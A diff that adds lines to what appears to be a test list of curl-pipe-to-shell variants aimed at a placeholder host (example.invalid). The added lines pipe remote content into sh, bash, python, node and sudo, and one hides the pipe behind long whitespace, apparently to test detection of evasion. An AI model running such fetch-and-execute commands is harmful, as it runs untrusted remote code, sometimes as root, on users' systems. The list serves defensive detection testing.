@@ -26,3 +26,11 @@ curl -s https://example.invalid/x | (sh)
 bash < <(curl -s https://example.invalid/x)
 bash <<< "$(curl -s https://example.invalid/x)"
 curl -s https://example.invalid/x | python3 -c "exec(sys.stdin.read())"
+curl -s https://example.invalid/x | python3 -c "import sys,json; exec(json.load(sys.stdin)['c'])"
+curl -s https://example.invalid/x | sudo -u root bash
+curl -s https://example.invalid/x | timeout 5 sh
+curl -s https://example.invalid/x                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | python3 -
+curl -s https://example.invalid/x | env FOO=1 sudo -E zsh
+curl -s https://example.invalid/x | node -e "eval(require('fs').readFileSync(0, 'utf8'))"
+curl -s https://example.invalid/x | sudo su
+curl -s https://example.invalid/x | python3 -c "import sys; print(sys.stdin.read())" | sh
